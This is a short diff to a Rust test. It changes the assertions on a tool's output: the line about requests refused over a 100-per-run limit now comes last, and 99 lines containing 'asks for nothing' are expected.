-    assert_eq!(lines[0], "200 more requests refused: one run takes 100 at most", "{o:?}");
-    assert_eq!(lines.iter().filter(|l| l.contains("asks for nothing")).count(), 100, "{o:?}");
-    assert_eq!(lines.len(), 101, "one line for all that was over the limit: {o:?}");
+    assert_eq!(lines.iter().filter(|l| l.contains("asks for nothing")).count(), 99, "{o:?}");
+    assert_eq!(lines[99..], ["200 more requests refused: one run takes 100 at most"], "one line for all that was over the limit: {o:?}");
 }
